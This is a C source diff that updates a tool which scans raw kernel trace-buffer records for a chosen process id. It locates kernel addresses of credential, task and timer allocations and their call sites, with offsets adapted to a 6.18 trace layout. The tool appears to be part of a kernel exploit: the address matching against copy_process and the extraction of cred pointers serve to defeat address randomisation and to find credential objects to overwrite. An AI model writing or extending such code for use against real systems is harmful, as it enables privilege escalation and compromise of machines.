@@ -1170,7 +1170,7 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
 {
     int cnt = 0;
 
-    for (size_t i = 8; i + 32 <= n; i += 4)
+    for (size_t i = 8; i + 40 <= n; i += 4)
     {
         unsigned long long site, ptr;
 
@@ -1184,10 +1184,12 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
          * Either field may carry the profile's size: SLUB reports the
          * request in bytes_req and the slab object size in bytes_alloc,
          * and they differ where the freelist word sits past the object
-         * (5.10.136: 264/272).  Same rule as scan_task_allocs.
+         * (5.10.136: 264/272).  Same rule as scan_task_allocs. The 6.18
+         * __string(name) record shifts both fields 8 bytes later.
          */
         if ((u64(b, i + 16) != TIMER_ALLOC &&
-             u64(b, i + 24) != TIMER_ALLOC) || !is_kernel_ptr(ptr))
+             u64(b, i + 24) != TIMER_ALLOC &&
+             u64(b, i + 32) != TIMER_ALLOC) || !is_kernel_ptr(ptr))
             continue;
         if (!cnt && first_site)
             *first_site = site;
@@ -1197,21 +1199,35 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
     return cnt;
 }
 
+/*
+ * kmem_cache_alloc record payload (ptr is at i in scan_cred_allocs, at i+8
+ * in the scanners). Older kernels carry bytes_req/bytes_alloc immediately
+ * after ptr; 6.18 inserts `__string(name, s->name)` (a 4-byte data_loc and
+ * padding) before them, moving both 8 bytes later.
+ */
+static int cred_sizes_at(const unsigned char *b, size_t ptr_pos)
+{
+    if (u64(b, ptr_pos + 8) == CRED_REQ &&
+        u64(b, ptr_pos + 16) == CRED_ALLOC)
+        return 1;
+    return u64(b, ptr_pos + 16) == CRED_REQ &&
+           u64(b, ptr_pos + 24) == CRED_ALLOC;
+}
+
 static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
                             unsigned long long *site_out,
                             unsigned long long *ptr_out)
 {
     int found = 0;
 
-    for (size_t i = 16; i + 24 <= n; i += 4)
+    for (size_t i = 16; i + 32 <= n; i += 4)
     {
         unsigned long long site, ptr;
 
         if (u32(b, i - 12) != (unsigned)pid)
             continue;
         ptr = u64(b, i);
-        if (!is_kernel_ptr(ptr) || u64(b, i + 8) != CRED_REQ ||
-            u64(b, i + 16) != CRED_ALLOC)
+        if (!is_kernel_ptr(ptr) || !cred_sizes_at(b, i))
             continue;
         site = u64(b, i - 8);
         if (!is_kernel_ptr(site))
@@ -1231,9 +1247,9 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
 {
     int found = 0;
 
-    for (size_t i = 8; i + 32 <= n; i += 4)
+    for (size_t i = 8; i + 40 <= n; i += 4)
     {
-        unsigned long long site, ptr, req, alloc;
+        unsigned long long site, ptr, req, alloc, req2, alloc2;
 
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
@@ -1243,10 +1259,15 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         ptr = u64(b, i + 8);
         req = u64(b, i + 16);
         alloc = u64(b, i + 24);
+        /* 6.18 inserts __string(name) before the sizes. */
+        req2 = u64(b, i + 24);
+        alloc2 = u64(b, i + 32);
         if (!is_kernel_ptr(ptr))
             continue;
         if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES &&
-            req != TASK_ALLOC_ALT && alloc != TASK_ALLOC_ALT)
+            req != TASK_ALLOC_ALT && alloc != TASK_ALLOC_ALT &&
+            req2 != TASK_ALLOC_BYTES && alloc2 != TASK_ALLOC_BYTES &&
+            req2 != TASK_ALLOC_ALT && alloc2 != TASK_ALLOC_ALT)
             continue;
         *out = ptr;
         found++;
@@ -1265,7 +1286,7 @@ static void diag_task_scan(const unsigned char *b, size_t n, int pid)
     int shown = 0, hits = 0;
     int low_hits = 0, size_hits = 0;
 
-    for (size_t i = 8; i + 32 <= n; i += 4)
+    for (size_t i = 8; i + 40 <= n; i += 4)
     {
         unsigned long long site, ptr, req, alloc, low;
 
@@ -1277,6 +1298,12 @@ static void diag_task_scan(const unsigned char *b, size_t n, int pid)
         alloc = u64(b, i + 24);
         if (!is_kernel_ptr(ptr))
             continue;
+        if ((req == 0 || (req > 65536 && alloc <= 65536)) &&
+            u64(b, i + 24) <= 65536)
+        {
+            req = u64(b, i + 24);
+            alloc = u64(b, i + 32);
+        }
         low = site & 0x1fffffULL;
         if (low == COPY_PROCESS_LOW21)
             low_hits++;
